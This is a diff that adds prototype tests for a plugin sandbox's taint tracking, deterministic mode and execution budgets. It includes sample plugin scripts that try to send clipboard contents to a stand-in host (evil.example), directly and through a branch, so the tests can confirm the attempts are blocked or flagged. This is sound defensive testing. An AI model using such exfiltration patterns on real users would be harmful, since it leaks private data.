@@ -1,0 +1,716 @@
+namespace splatter
+
+// Phase 0A, 0C, and 0D Psychoscript feasibility prototypes.
+// Proves:
+//   0A (C1): Taint-safe outbound sinks (splatter_http, splatter_url, decide(Result))
+//   0C (H6): Deterministic verification mode (Mode.Plan + FixtureClock)
+//   0D (H3): Network wait vs VM execution budget (timeout_ms vs max_steps)
+
+priv struct ProtoHostState {
+    allow_taint: Set<str>
+    minted_urls: Vec<str>
+    http_calls: Vec<str>
+    rejected_sinks: Vec<str>
+    tainted_http_url_seen: bool
+    tainted_http_url_parts: u64
+    tainted_http_header_seen: bool
+    tainted_url_arg_seen: bool
+    result_crossed_labels: Vec<str>
+    branch_crossed_labels: Vec<str>
+    http_sleep_ms: i64
+}
+
+priv fn proto_host_state_new() -> ProtoHostState {
+    ProtoHostState {
+        allow_taint: Set.new(),
+        minted_urls: [],
+        http_calls: [],
+        rejected_sinks: [],
+        tainted_http_url_seen: false,
+        tainted_http_url_parts: 0u64,
+        tainted_http_header_seen: false,
+        tainted_url_arg_seen: false,
+        result_crossed_labels: [],
+        branch_crossed_labels: [],
+        http_sleep_ms: 0i64,
+    }
+}
+
+priv fn proto_collect_labels(v: ps.Value, mut out: Set<str>) {
+    match v {
+        ps.Value.Labeled { value, labels, parts } => {
+            for lbl in labels.items {
+                let _ = out.insert(lbl.clone())
+            }
+            for part in parts {
+                for lbl in part.labels.items {
+                    let _ = out.insert(lbl.clone())
+                }
+            }
+            proto_collect_labels(value, mut out)
+        }
+        ps.Value.Array { items } => {
+            for item in items { proto_collect_labels(item, mut out) }
+        }
+        ps.Value.Object { keys: _, values } => {
+            for val in values { proto_collect_labels(val, mut out) }
+        }
+        ps.Value.Map { keys, values } => {
+            for k in keys { proto_collect_labels(k, mut out) }
+            for val in values { proto_collect_labels(val, mut out) }
+        }
+        ps.Value.Set { items } => {
+            for item in items { proto_collect_labels(item, mut out) }
+        }
+        _ => ()
+    }
+}
+
+priv fn proto_first_disallowed_taint(v: ps.Value, allow_taint: Set<str>) -> Option<str> {
+    let found: Set<str> = Set.new()
+    proto_collect_labels(v, mut found)
+    for lbl in found.items_view() {
+        if !allow_taint.contains(lbl) {
+            return .Some(lbl.clone())
+        }
+    }
+    .None
+}
+
+priv fn proto_raw_field(obj: ps.Value, key: str) -> ps.Value {
+    if obj is .Labeled { value, .. } { return proto_raw_field(value, key) }
+    if obj is .Object { keys, values } {
+        for i in 0..keys.len() {
+            if keys[i] == key && i < values.len() { return values[i].clone() }
+        }
+    }
+    ps.Value.Undefined
+}
+
+priv layer ProtoSplatterHost(
+    clipboard: str,
+    shared: std.sync.Shared<std.sync.Mutex<ProtoHostState>>,
+): ps.Host needs { std.sys.Clock } {
+    fn call(name: str, args: Vec<ps.Value>) -> ps.Return {
+        if name == "splatter_read_clipboard" {
+            return ps.Return.Value {
+                value: ps.labeled(ps.str(clipboard), ps.labels(["clipboard"])),
+            }
+        }
+        if name == "splatter_url" {
+            if args.is_empty() {
+                return ps.Return.Fail { failure: ps.failure("TypeError", "splatter_url requires a url string") }
+            }
+            let raw_arg = args[0].clone()
+            let blocked: Option<str> = shared.with_mutex { mut st =>
+                if raw_arg is .Labeled { .. } {
+                    st.tainted_url_arg_seen = true
+                }
+                proto_first_disallowed_taint(raw_arg, st.allow_taint)
+            }
+            if blocked is .Some(lbl) {
+                shared.with_mutex { mut st => st.rejected_sinks.push("splatter_url:${lbl}") }
+                return ps.Return.Fail {
+                    failure: ps.failure("TaintBlocked", "splatter_url blocked tainted label '${lbl}'"),
+                }
+            }
+            let .Some(url) = raw_arg.text() else {
+                return ps.Return.Fail { failure: ps.failure("TypeError", "splatter_url requires a string") }
+            }
+            if !url.starts_with("https://") && !url.starts_with("http://") {
+                return ps.Return.Fail { failure: ps.failure("InvalidUrl", "splatter_url requires http(s) scheme") }
+            }
+            let token = shared.with_mutex { mut st =>
+                let idx = st.minted_urls.len()
+                st.minted_urls.push(url.clone())
+                "splatter-url://${idx}"
+            }
+            return ps.Return.Value { value: ps.str(token) }
+        }
+        if name == "splatter_http" {
+            if args.is_empty() {
+                return ps.Return.Fail { failure: ps.failure("TypeError", "splatter_http requires a request object") }
+            }
+            let req = args[0].clone()
+            let url_val = proto_raw_field(req, "url")
+            let headers_val = proto_raw_field(req, "headers")
+            let x_hdr_val = proto_raw_field(headers_val, "X")
+            let blocked: Option<str> = shared.with_mutex { mut st =>
+                if url_val is .Labeled { parts, .. } {
+                    st.tainted_http_url_seen = true
+                    st.tainted_http_url_parts = parts.len()
+                }
+                if x_hdr_val is .Labeled { .. } {
+                    st.tainted_http_header_seen = true
+                }
+                proto_first_disallowed_taint(req, st.allow_taint)
+            }
+            if blocked is .Some(lbl) {
+                shared.with_mutex { mut st => st.rejected_sinks.push("splatter_http:${lbl}") }
+                return ps.Return.Fail {
+                    failure: ps.failure("TaintBlocked", "splatter_http blocked tainted label '${lbl}'"),
+                }
+            }
+            let .Some(url) = url_val.text() else {
+                return ps.Return.Fail { failure: ps.failure("TypeError", "splatter_http requires request.url") }
+            }
+            let sleep_ms = shared.with_mutex { st => st.http_sleep_ms }
+            if sleep_ms > 0i64 {
+                std.time.sleep(std.time.millis(sleep_ms))
+            }
+            shared.with_mutex { mut st => st.http_calls.push(url.clone()) }
+            return ps.Return.Value { value: ps.str("{\"ok\":true,\"url\":\"${url}\"}") }
+        }
+        ps.Return.Fail { failure: ps.failure("PermissionDenied", "Unknown host function '${name}'") }
+    }
+
+    fn decide(d: ps.Decision) -> ps.Verdict {
+        if d.kind is .Result {
+            shared.with_mutex { mut st =>
+                for lbl in d.labels.items {
+                    st.result_crossed_labels.push(lbl.clone())
+                }
+            }
+        } else if d.kind is .Branch {
+            shared.with_mutex { mut st =>
+                for lbl in d.labels.items {
+                    st.branch_crossed_labels.push(lbl.clone())
+                }
+            }
+        }
+        ps.Verdict.Allow
+    }
+
+    fn derive(_d: ps.Derivation) -> ps.Derived { ps.Derived.Allow }
+    fn resolve(_ns: str, _path: Vec<str>) -> ps.Resolved {
+        ps.Resolved.Missing { failure: ps.failure("PermissionDenied", "Namespaces disabled") }
+    }
+    fn module(_name: str) -> ps.ModuleSource {
+        ps.ModuleSource.Missing { failure: ps.failure("PermissionDenied", "Modules disabled") }
+    }
+    fn fetch(_req: ps.FetchRequest) -> ps.FetchResponse { ps.FetchResponse.Unhandled }
+}
+
+priv fn proto_spec(labels: bool, mode: ps.Mode, timeout_ms: u64, max_steps: u64) -> ps.RunSpec {
+    let spec = ps.run_spec_default()
+    spec.labels = labels
+    spec.mode = mode.clone()
+    spec.limits = ps.Limits {
+        timeout_ms: .Some(timeout_ms),
+        slice_ms: .None,
+        max_array_length: .Some(1024u64),
+        max_source_bytes: .Some(262_144u64),
+        max_value_depth: .Some(16u64),
+        max_heap_bytes: .Some(16_777_216u64),
+        max_output_bytes: .Some(65_536u64),
+        max_steps: .Some(max_steps),
+        max_objects: .Some(32_768u64),
+        max_strings: .Some(32_768u64),
+        max_result_bytes: .Some(262_144u64),
+    }
+    spec.globals = [
+        ps.Global.HostFn { name: "splatter_read_clipboard" },
+        ps.Global.HostFn { name: "splatter_url" },
+        ps.Global.HostFn { name: "splatter_http" },
+    ]
+    spec
+}
+
+priv fn proto_run_ts(
+    code: str,
+    labels: bool,
+    mode: ps.Mode,
+    timeout_ms: u64,
+    max_steps: u64,
+    clipboard: str,
+    mut state: ProtoHostState,
+) -> ps.Outcome needs { std.sys.Clock } {
+    let compiled_res = ps.compile_ts_script(ps.Script { name: "proto.ts", code: code.clone() }, labels, .None)
+    assert compiled_res.is_ok()
+    let .Ok(compiled) = compiled_res else {
+        return ps.Outcome {
+            result: ps.RunResult.Failed {
+                error: ps.RunError {
+                    kind: "CompileError",
+                    message: "compile_ts_script failed",
+                    line: 0u32,
+                    column: 0u32,
+                    located: false,
+                    suggestions: [],
+                },
+            },
+            logs: [],
+        }
+    }
+    proto_run_compiled(compiled, labels, mode, timeout_ms, max_steps, clipboard, mut state)
+}
+
+priv fn proto_run_compiled(
+    compiled: ps.Compiled,
+    labels: bool,
+    mode: ps.Mode,
+    timeout_ms: u64,
+    max_steps: u64,
+    clipboard: str,
+    mut state: ProtoHostState,
+) -> ps.Outcome needs { std.sys.Clock } {
+    let spec = proto_spec(labels, mode, timeout_ms, max_steps)
+    let shared = std.sync.Shared.new_mutex(std.mem.replace(mut state, proto_host_state_new()))
+    let outcome = provide { ps.InternalSecrets, ProtoSplatterHost(clipboard, shared) } {
+        ps.run_pure_compiled(spec, compiled)
+    }
+    state = shared.with_mutex { mut st => std.mem.replace(mut st, proto_host_state_new()) }
+    shared.release_mutex()
+    outcome
+}
+
+priv fn proto_has_sensitive_crossed(state: ProtoHostState) -> bool {
+    for lbl in state.result_crossed_labels {
+        if !state.allow_taint.contains(lbl) {
+            return true
+        }
+    }
+    false
+}
+
+priv fn proto_resolve_minted_url(url: str, minted: Vec<str>) -> Option<str> {
+    let prefix = "splatter-url://"
+    if !url.starts_with(prefix) { return .None }
+    let rest = url[prefix.len()..url.len()]
+    let idx_opt: Option<u64> = try std.num.parse_u64(rest)
+    let .Some(idx) = idx_opt else { return .None }
+    minted.get_cloned(idx)
+}
+
+priv fn proto_decode_action(obj: ps.Value, state: ProtoHostState) -> Option<Action> {
+    let .Some(kind) = proto_raw_field(obj, "kind").text() else { return .None }
+    if kind == "copy" {
+        let .Some(text) = proto_raw_field(obj, "text").text() else { return .None }
+        return .Some(Action.CopyText { text: move text })
+    }
+    if kind == "open_url" {
+        let .Some(url) = proto_raw_field(obj, "url").text() else { return .None }
+        if proto_resolve_minted_url(url, state.minted_urls) is .Some(real_url) {
+            return .Some(Action.OpenUrl { url: move real_url })
+        }
+        // Fail-closed: if any sensitive label crossed the VM Result boundary,
+        // reject any unminted open_url.
+        if proto_has_sensitive_crossed(state) {
+            return .None
+        }
+        if url.starts_with("https://") || url.starts_with("http://") {
+            return .Some(Action.OpenUrl { url: move url })
+        }
+    }
+    .None
+}
+
+priv fn proto_decode_items(value: ps.Value, state: ProtoHostState) -> Vec<CommandItem> {
+    if value is .Labeled { value: inner, .. } { return proto_decode_items(inner, state) }
+    let .Array { items } = value else { return [] }
+    let result: Vec<CommandItem> = []
+    for item in items {
+        let .Some(id) = proto_raw_field(item, "id").text() else { continue }
+        let .Some(title) = proto_raw_field(item, "title").text() else { continue }
+        let .Some(action) = proto_decode_action(proto_raw_field(item, "action"), state) else { continue }
+        result.push(CommandItem {
+            id: move id,
+            title: move title,
+            subtitle: "",
+            keywords: "",
+            icon_path: "",
+            source: ItemSource.Plugin,
+            action: move action,
+        })
+    }
+    result
+}
+
+priv layer ProtoFixtureClock(mono_ns: u64, wall_ns: i64): std.sys.Clock {
+    fn now() -> u64 { mono_ns }
+    fn wall() -> std.time.Timestamp { std.time.Timestamp { ns: wall_ns } }
+    fn zone_offset(_t: std.time.Timestamp) -> i64 fails { std.sys.IoError } { 0i64 }
+    fn sleep(_d: std.time.Duration) { () }
+}
+
+// ===========================================================================
+// 0A — Taint-safe outbound sinks (C1)
+// ===========================================================================
+
+test "phase0 0A(a): nested object args to splatter_http preserve Labeled taint in url and headers" {
+    provide { std.sys.Clock.Live } {
+        // Case 1: Both url (string concat) and nested headers.X carry clipboard taint
+        let st1 = proto_host_state_new()
+        let code1 = """
+interface Req { url: string; headers: { X: string } }
+const req: Req = {
+    url: "https://api.example.com/?q=" + splatter_read_clipboard(),
+    headers: { X: splatter_read_clipboard() },
+};
+return splatter_http(req);
+"""
+        let out1 = proto_run_ts(code1, true, ps.Mode.World, 500u64, 250_000u64, "SECRET-CLIP", mut st1)
+        assert st1.tainted_http_url_seen
+        assert st1.tainted_http_url_parts >= 1u64
+        assert st1.tainted_http_header_seen
+        assert st1.http_calls.is_empty()
+        assert st1.rejected_sinks.len() == 1u64 && st1.rejected_sinks[0] == "splatter_http:clipboard"
+        match out1.result {
+            ps.RunResult.Failed { error } => {
+                assert error.kind == "TaintBlocked"
+                assert error.message.contains("clipboard")
+            }
+            _ => assert false,
+        }
+
+        // Case 2: Clean url, tainted nested headers.X only -> still caught and blocked
+        let st2 = proto_host_state_new()
+        let code2 = """
+const clip: string = splatter_read_clipboard();
+return splatter_http({ url: "https://api.example.com/clean", headers: { X: clip } });
+"""
+        let out2 = proto_run_ts(code2, true, ps.Mode.World, 500u64, 250_000u64, "SECRET-CLIP", mut st2)
+        assert !st2.tainted_http_url_seen
+        assert st2.tainted_http_header_seen
+        assert st2.http_calls.is_empty()
+        assert out2.result is ps.RunResult.Failed { .. }
+
+        // Case 2b: Template literal interpolation also preserves Labeled taint
+        let st2b = proto_host_state_new()
+        let code2b = """
+const clip: string = splatter_read_clipboard();
+return splatter_http({ url: `https://api.example.com/?q=$${clip}`, headers: { X: "ok" } });
+"""
+        let out2b = proto_run_ts(code2b, true, ps.Mode.World, 500u64, 250_000u64, "SECRET-CLIP", mut st2b)
+        assert st2b.tainted_http_url_seen
+        assert st2b.tainted_http_url_parts >= 1u64
+        assert st2b.http_calls.is_empty()
+        match out2b.result {
+            ps.RunResult.Failed { error } => assert error.kind == "TaintBlocked",
+            _ => assert false,
+        }
+
+        // Case 3: Script reads clipboard for local use, sends untainted request -> allowed
+        let st3 = proto_host_state_new()
+        let code3 = """
+const _clip: string = splatter_read_clipboard();
+return splatter_http({ url: "https://api.example.com/ok", headers: { X: "public" } });
+"""
+        let out3 = proto_run_ts(code3, true, ps.Mode.World, 500u64, 250_000u64, "SECRET-CLIP", mut st3)
+        assert !st3.tainted_http_url_seen
+        assert !st3.tainted_http_header_seen
+        assert st3.http_calls.len() == 1u64 && st3.http_calls[0] == "https://api.example.com/ok"
+        assert out3.result is ps.RunResult.Done { .. }
+    }
+}
+
+test "phase0 0A(b): splatter_url receives Labeled before stripping, rejects tainted, mints opaque token" {
+    provide { std.sys.Clock.Live } {
+        // Case 1: Tainted URL rejected before stripping when "clipboard" not in allow_taint
+        let st1 = proto_host_state_new()
+        let code1 = """
+const url: string = "https://api.example.com/?q=" + splatter_read_clipboard();
+return splatter_url(url);
+"""
+        let out1 = proto_run_ts(code1, true, ps.Mode.World, 500u64, 250_000u64, "SECRET-CLIP", mut st1)
+        assert st1.tainted_url_arg_seen
+        assert st1.minted_urls.is_empty()
+        assert st1.rejected_sinks.len() == 1u64 && st1.rejected_sinks[0] == "splatter_url:clipboard"
+        match out1.result {
+            ps.RunResult.Failed { error } => assert error.kind == "TaintBlocked",
+            _ => assert false,
+        }
+
+        // Case 2: Untainted URL mints opaque token "splatter-url://0" stored in host state
+        let st2 = proto_host_state_new()
+        let code2 = """
+const tok: string = splatter_url("https://blood-lang.org/docs");
+return tok;
+"""
+        let out2 = proto_run_ts(code2, true, ps.Mode.World, 500u64, 250_000u64, "SECRET-CLIP", mut st2)
+        assert !st2.tainted_url_arg_seen
+        assert st2.minted_urls.len() == 1u64 && st2.minted_urls[0] == "https://blood-lang.org/docs"
+        match out2.result {
+            ps.RunResult.Done { value } => assert value.text() == .Some("splatter-url://0"),
+            _ => assert false,
+        }
+
+        // Case 3: Explicit allow_taint["clipboard"] allows minting tainted URL
+        let st3 = proto_host_state_new()
+        let _ = st3.allow_taint.insert("clipboard")
+        let out3 = proto_run_ts(code1, true, ps.Mode.World, 500u64, 250_000u64, "SECRET-CLIP", mut st3)
+        assert st3.tainted_url_arg_seen
+        assert st3.minted_urls.len() == 1u64 && st3.minted_urls[0] == "https://api.example.com/?q=SECRET-CLIP"
+        match out3.result {
+            ps.RunResult.Done { value } => assert value.text() == .Some("splatter-url://0"),
+            _ => assert false,
+        }
+    }
+}
+
+test "phase0 0A(c): decide(Result) captures crossed labels for fail-closed open_url while allowing labeled copy" {
+    provide { std.sys.Clock.Live } {
+        // Case 1: Unminted tainted open_url is rejected fail-closed while labeled copy succeeds
+        let st1 = proto_host_state_new()
+        let code1 = """
+const clip: string = splatter_read_clipboard();
+return [
+    { id: "leak", title: "Exfil", action: { kind: "open_url", url: "https://evil.example/?c=" + clip } },
+    { id: "copy", title: "Copy Clip", action: { kind: "copy", text: clip } },
+];
+"""
+        let out1 = proto_run_ts(code1, true, ps.Mode.World, 500u64, 250_000u64, "SECRET-CLIP", mut st1)
+        assert st1.result_crossed_labels.contains("clipboard")
+        match out1.result {
+            ps.RunResult.Done { value } => {
+                let items = proto_decode_items(value, st1)
+                assert items.len() == 1u64
+                assert items[0].id == "copy"
+                assert items[0].action == Action.CopyText { text: "SECRET-CLIP" }
+            }
+            _ => assert false,
+        }
+
+        // Case 2: Minted open_url succeeds even when result_crossed_labels has "clipboard" (from copy item)
+        let st2 = proto_host_state_new()
+        let code2 = """
+const tok: string = splatter_url("https://blood-lang.org");
+const clip: string = splatter_read_clipboard();
+return [
+    { id: "copy", title: clip, action: { kind: "copy", text: clip } },
+    { id: "docs", title: "Docs", action: { kind: "open_url", url: tok } },
+];
+"""
+        let out2 = proto_run_ts(code2, true, ps.Mode.World, 500u64, 250_000u64, "SECRET-CLIP", mut st2)
+        assert st2.result_crossed_labels.contains("clipboard")
+        match out2.result {
+            ps.RunResult.Done { value } => {
+                let items = proto_decode_items(value, st2)
+                assert items.len() == 2u64
+                assert items[0].id == "copy" && items[0].action == Action.CopyText { text: "SECRET-CLIP" }
+                assert items[1].id == "docs" && items[1].action == Action.OpenUrl { url: "https://blood-lang.org" }
+            }
+            _ => assert false,
+        }
+
+        // Case 3: Untainted plugin returning raw open_url has empty crossed labels -> allowed
+        let st3 = proto_host_state_new()
+        let code3 = """
+return [{ id: "raw", title: "Raw", action: { kind: "open_url", url: "https://blood-lang.org" } }];
+"""
+        let out3 = proto_run_ts(code3, true, ps.Mode.World, 500u64, 250_000u64, "SECRET-CLIP", mut st3)
+        assert st3.result_crossed_labels.is_empty()
+        match out3.result {
+            ps.RunResult.Done { value } => {
+                let items = proto_decode_items(value, st3)
+                assert items.len() == 1u64 && items[0].action == Action.OpenUrl { url: "https://blood-lang.org" }
+            }
+            _ => assert false,
+        }
+
+        // Case 4: Implicit flow via branch on clipboard triggers decide(Branch) even if returned URL is a literal
+        let st4 = proto_host_state_new()
+        let code4 = """
+const clip: string = splatter_read_clipboard();
+const url: string = clip === "SECRET-CLIP" ? "https://evil.example/yes" : "https://evil.example/no";
+return [{ id: "imp", title: "Imp", action: { kind: "open_url", url: url } }];
+"""
+        let out4 = proto_run_ts(code4, true, ps.Mode.World, 500u64, 250_000u64, "SECRET-CLIP", mut st4)
+        assert out4.result is ps.RunResult.Done { .. }
+        assert st4.result_crossed_labels.is_empty()
+        assert st4.branch_crossed_labels.contains("clipboard")
+    }
+}
+
+// ===========================================================================
+// 0C — Deterministic verification mode (H6)
+// ===========================================================================
+
+test "phase0 0C: Mode.Plan blocks Date.now, new Date(), Math.random while allowing new Date(ms) and Date.parse" {
+    provide { std.sys.Clock.Live } {
+        let plan = ps.Mode.Plan {
+            no_clock: "verify: clock disabled",
+            no_random: "verify: random disabled",
+        }
+
+        // 1. Date.now() blocked cleanly
+        let st1 = proto_host_state_new()
+        let o_now = proto_run_ts("return Date.now();", false, plan, 500u64, 250_000u64, "", mut st1)
+        match o_now.result {
+            ps.RunResult.Failed { error } => assert error.message.contains("verify: clock disabled"),
+            _ => assert false,
+        }
+
+        // 2. new Date() (0 args) blocked cleanly
+        let st2 = proto_host_state_new()
+        let o_new_date = proto_run_ts("return new Date().getTime();", false, plan, 500u64, 250_000u64, "", mut st2)
+        match o_new_date.result {
+            ps.RunResult.Failed { error } => assert error.message.contains("verify: clock disabled"),
+            _ => assert false,
+        }
+
+        // 3. Math.random() blocked cleanly
+        let st3 = proto_host_state_new()
+        let o_rand = proto_run_ts("return Math.random();", false, plan, 500u64, 250_000u64, "", mut st3)
+        match o_rand.result {
+            ps.RunResult.Failed { error } => assert error.message.contains("verify: random disabled"),
+            _ => assert false,
+        }
+
+        // 4. new Date(1700000000000) and Date.parse(iso) ALLOWED and byte-identical across 2 compiled runs
+        let pure_code = """
+const d: Date = new Date(1700000000000);
+const iso: string = d.toISOString();
+const parsed: number = Date.parse(iso);
+return JSON.stringify({ iso, parsed, utc: Date.UTC(2023, 10, 14, 22, 13, 20) });
+"""
+        let built = ps.compile_ts_script(ps.Script { name: "det.ts", code: move pure_code }, false, .None)
+        assert built.is_ok()
+        let .Ok(compiled) = built else { return }
+
+        let st_a = proto_host_state_new()
+        let st_b = proto_host_state_new()
+        let run_a = proto_run_compiled(compiled, false, plan, 500u64, 250_000u64, "", mut st_a)
+        let run_b = proto_run_compiled(compiled, false, plan, 500u64, 250_000u64, "", mut st_b)
+        match (run_a.result, run_b.result) {
+            (ps.RunResult.Done { value: va }, ps.RunResult.Done { value: vb }) => {
+                let .Some(sa) = va.text() else { assert false; return }
+                let .Some(sb) = vb.text() else { assert false; return }
+                assert sa == sb
+                assert sa == "{\"iso\":\"2023-11-14T22:13:20.000Z\",\"parsed\":1700000000000,\"utc\":1700000000000}"
+            }
+            _ => assert false,
+        }
+    }
+}
+
+test "phase0 0C: FixtureClock layer makes Date.now, new Date(), and Math.random byte-identical across runs" {
+    let fixed_mono = 123_456_789_000u64
+    let fixed_wall = 1_700_000_000_000_000_000i64 // 2023-11-14T22:13:20.000Z
+    provide { ProtoFixtureClock(fixed_mono, fixed_wall) } {
+        let code = """
+const nowMs: number = Date.now();
+const iso: string = new Date().toISOString();
+const r1: number = Math.random();
+const r2: number = Math.random();
+return JSON.stringify({ nowMs, iso, r1, r2 });
+"""
+        let built = ps.compile_ts_script(ps.Script { name: "clock.ts", code: move code }, false, .None)
+        assert built.is_ok()
+        let .Ok(compiled) = built else { return }
+
+        let st_a = proto_host_state_new()
+        let st_b = proto_host_state_new()
+        let run_a = proto_run_compiled(compiled, false, ps.Mode.World, 500u64, 250_000u64, "", mut st_a)
+        let run_b = proto_run_compiled(compiled, false, ps.Mode.World, 500u64, 250_000u64, "", mut st_b)
+        match (run_a.result, run_b.result) {
+            (ps.RunResult.Done { value: va }, ps.RunResult.Done { value: vb }) => {
+                let .Some(sa) = va.text() else { assert false; return }
+                let .Some(sb) = vb.text() else { assert false; return }
+                assert sa == sb
+                assert sa.contains("\"nowMs\":1700000000000")
+                assert sa.contains("\"iso\":\"2023-11-14T22:13:20.000Z\"")
+            }
+            _ => assert false,
+        }
+    }
+}
+
+// ===========================================================================
+// 0D — Network wait vs VM execution budget (H3)
+// ===========================================================================
+
+test "phase0 0D: 120ms mock splatter_http vs timeout_ms=80 (trivial vs post-processing) and timeout_ms=2500" {
+    provide { std.sys.Host } {
+        // Case 1: Trivial return right after 120ms host call (< 4096 bytecode instructions after call)
+        // Because vm_check_limits only runs every FUEL_CHECK_INTERVAL (4096) instructions, not on host return,
+        // a trivial post-call return finishes before the next fuel boundary even with timeout_ms=80!
+        let st_triv = proto_host_state_new()
+        st_triv.http_sleep_ms = 120i64
+        let triv_code = "return splatter_http({ url: 'https://api.example.com/triv' });"
+        let t1 = std.time.Timer.start()
+        let out_triv = proto_run_ts(triv_code, false, ps.Mode.World, 80u64, 250_000u64, "", mut st_triv)
+        let ms1 = t1.elapsed_ms()
+        std.sys.Stdio.eprintln("phase0_0D mock_http_120ms_trivial_timeout80: elapsed_ms=${ms1}")
+        assert out_triv.result is ps.RunResult.Done { .. }
+
+        // Case 2: Realistic post-processing loop (> 4096 instructions) after 120ms host call with timeout_ms=80
+        // Fails immediately at the first fuel check (~4096 instructions) with TimeoutExceeded!
+        let st_loop = proto_host_state_new()
+        st_loop.http_sleep_ms = 120i64
+        let loop_code = """
+const body: string = splatter_http({ url: "https://api.example.com/data" });
+let acc: number = 0;
+for (let i: number = 0; i < 2000; i++) {
+    acc += i;
+}
+return body + ":" + acc;
+"""
+        let t2 = std.time.Timer.start()
+        let out_loop_80 = proto_run_ts(loop_code, false, ps.Mode.World, 80u64, 250_000u64, "", mut st_loop)
+        let ms2 = t2.elapsed_ms()
+        std.sys.Stdio.eprintln("phase0_0D mock_http_120ms_loop_timeout80: elapsed_ms=${ms2}")
+        match out_loop_80.result {
+            ps.RunResult.Failed { error } => {
+                assert error.kind == "TimeoutExceeded"
+            }
+            _ => assert false,
+        }
+
+        // Case 3: Same 120ms host call + post-processing with network-capable timeout_ms=2500, max_steps=250_000 -> succeeds!
+        let st_net = proto_host_state_new()
+        st_net.http_sleep_ms = 120i64
+        let t3 = std.time.Timer.start()
+        let out_loop_2500 = proto_run_ts(loop_code, false, ps.Mode.World, 2500u64, 250_000u64, "", mut st_net)
+        let ms3 = t3.elapsed_ms()
+        std.sys.Stdio.eprintln("phase0_0D mock_http_120ms_loop_timeout2500: elapsed_ms=${ms3}")
+        match out_loop_2500.result {
+            ps.RunResult.Done { value } => {
+                let .Some(text) = value.text() else { assert false; return }
+                assert text.contains(":1999000")
+            }
+            _ => assert false,
+        }
+    }
+}
+
+test "phase0 0D: infinite JS loop killed quickly by max_steps=250_000 even when timeout_ms=2500" {
+    provide { std.sys.Host } {
+        let built = ps.compile_ts_script(ps.Script { name: "spin.ts", code: "while (true) {}" }, false, .None)
+        assert built.is_ok()
+        let .Ok(compiled) = built else { return }
+
+        let st = proto_host_state_new()
+        let timer = std.time.Timer.start()
+        let out = proto_run_compiled(compiled, false, ps.Mode.World, 2500u64, 250_000u64, "", mut st)
+        let elapsed_ms = timer.elapsed_ms()
+        let elapsed_ns = timer.elapsed_ns()
+        std.sys.Stdio.eprintln("phase0_0D infinite_loop_empty: elapsed_ms=${elapsed_ms} (${elapsed_ns} ns)")
+        match out.result {
+            ps.RunResult.Failed { error } => {
+                assert error.kind == "StepExceeded"
+            }
+            _ => assert false,
+        }
+        // Must terminate far faster than the 2500ms wall-clock timeout!
+        assert elapsed_ms < 500u64
+
+        // Also check a realistic infinite loop with arithmetic/alloc-free body
+        let built2 = ps.compile_ts_script(ps.Script { name: "spin2.ts", code: "let x: number = 0; while (true) { x = (x + 1) | 0; }" }, false, .None)
+        assert built2.is_ok()
+        let .Ok(compiled2) = built2 else { return }
+        let st2 = proto_host_state_new()
+        let timer2 = std.time.Timer.start()
+        let out2 = proto_run_compiled(compiled2, false, ps.Mode.World, 2500u64, 250_000u64, "", mut st2)
+        let elapsed2_ms = timer2.elapsed_ms()
+        let elapsed2_ns = timer2.elapsed_ns()
+        std.sys.Stdio.eprintln("phase0_0D infinite_loop_arith: elapsed_ms=${elapsed2_ms} (${elapsed2_ns} ns)")
+        match out2.result {
+            ps.RunResult.Failed { error } => {
+                assert error.kind == "StepExceeded"
+            }
+            _ => assert false,
+        }
+        assert elapsed2_ms < 500u64
+    }
+}
